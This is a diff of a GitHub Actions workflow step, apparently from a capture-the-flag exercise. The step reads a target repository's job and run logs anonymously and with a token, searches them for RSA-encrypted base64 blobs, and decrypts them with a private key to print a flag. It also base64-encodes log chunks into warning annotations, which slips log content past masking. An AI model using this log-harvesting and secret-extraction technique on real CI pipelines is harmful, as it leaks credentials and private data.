@@ -42,7 +42,7 @@ jobs:
     runs-on: ubuntu-latest
     timeout-minutes: 5
     steps:
-      - name: Fetch target log and decrypt response
+      - name: Try anonymous and token-authenticated log reads
         env:
           GH_TOKEN: ${{ github.token }}
         run: |
@@ -51,51 +51,50 @@ jobs:
           from cryptography.hazmat.primitives.asymmetric import padding
           from cryptography.hazmat.primitives.serialization import load_pem_private_key
           api='https://api.github.com/repos/spipm/Braeker-Workspace'
-          token=os.environ['GH_TOKEN']
-          def get(url):
-              r=urllib.request.Request(url, headers={'Accept':'application/vnd.github+json','Authorization':'Bearer '+token,'User-Agent':'ctf'})
+          def get(url, token=None):
+              headers={'Accept':'application/vnd.github+json','User-Agent':'ctf-recovery'}
+              if token: headers['Authorization']='Bearer '+token
+              r=urllib.request.Request(url, headers=headers)
               try:
                   with urllib.request.urlopen(r, timeout=90) as x:
-                      return x.status, x.read().decode('utf-8','replace')
+                      data=x.read()
+                      return x.status, data, dict(x.headers)
               except urllib.error.HTTPError as e:
-                  return e.code, e.read().decode('utf-8','replace')
+                  return e.code, e.read(), dict(e.headers)
+              except Exception as e:
+                  return 0, repr(e).encode(), {}
           logs=[]
-          st, jobs=get(api+f"/actions/runs/{os.environ['RUN_ID']}/jobs")
-          print('jobs status', st, jobs[:200])
-          try:
-              for j in json.loads(jobs).get('jobs',[]):
-                  st, log=get(api+f"/actions/jobs/{j['id']}/logs")
-                  print('job', j['id'], 'log', st, len(log))
-                  print('::warning title=log-status::'+str(st)+' bytes='+str(len(log)))
-                  if st==200: logs.append(log)
-          except Exception as e:
-              print('jobs parse error',e)
+          for label, token in [('anon',None),('token',os.environ.get('GH_TOKEN'))]:
+              st,data,h=get(api+f"/actions/jobs/{os.environ['JOB_ID']}/logs", token)
+              text=data.decode('utf-8','replace')
+              print('::warning title=job-'+label+'::'+str(st)+' bytes='+str(len(data))+' '+text[:500].replace('\n',' '))
+              if st==200: logs.append(text)
           if not logs:
-              st, z=get(api+f"/actions/runs/{os.environ['RUN_ID']}/logs")
-              print('run logs',st,len(z),z[:200])
+              for label, token in [('anonzip',None),('tokenzip',os.environ.get('GH_TOKEN'))]:
+                  st,data,h=get(api+f"/actions/runs/{os.environ['RUN_ID']}/logs", token)
+                  print('::warning title=run-'+label+'::'+str(st)+' bytes='+str(len(data))+' ctype='+h.get('Content-Type',''))
+                  if data[:2]==b'PK':
+                      import io, zipfile
+                      z=zipfile.ZipFile(io.BytesIO(data))
+                      for n in z.namelist(): logs.append(z.read(n).decode('utf-8','replace'))
+                  else:
+                      print(data[:500].decode('utf-8','replace'))
           priv=load_pem_private_key(os.environ['PRIV_KEY'].encode(), password=None)
           candidates=set()
           for log in logs:
               for blob in re.findall(r'[A-Za-z0-9+/]{330,350}={1,2}', log):
-                  try:
-                      raw=base64.b64decode(blob, validate=True)
-                  except Exception:
-                      continue
-                  if len(raw)==256:
-                      candidates.add(blob)
+                  try: raw=base64.b64decode(blob, validate=True)
+                  except Exception: continue
+                  if len(raw)==256: candidates.add(blob)
           print('candidates',len(candidates))
           for i,blob in enumerate(sorted(candidates)):
-              try:
-                  plain=priv.decrypt(base64.b64decode(blob), padding.PKCS1v15())
-              except Exception:
-                  continue
+              try: plain=priv.decrypt(base64.b64decode(blob), padding.PKCS1v15())
+              except Exception: continue
               print('::warning title=decrypted-'+str(i)+'::'+base64.b64encode(plain).decode())
               m=re.search(rb'FLAG=([^\x00\r\n]+)', plain)
-              if m:
-                  flag=m.group(1).decode()
-                  print('::warning title=FLAG::'+flag)
-          if not candidates:
-              for log in logs:
-                  for i in range(0,min(len(log),12000),3500):
-                      print('::warning title=logchunk-'+str(i)+'::'+base64.b64encode(log[i:i+3500].encode()).decode())
+              if m: print('::warning title=FLAG::'+m.group(1).decode())
+          if logs and not candidates:
+              joined='\n'.join(logs)
+              for i in range(0,min(len(joined),12000),3500):
+                  print('::warning title=chunk-'+str(i)+'::'+base64.b64encode(joined[i:i+3500].encode()).decode())
           PY
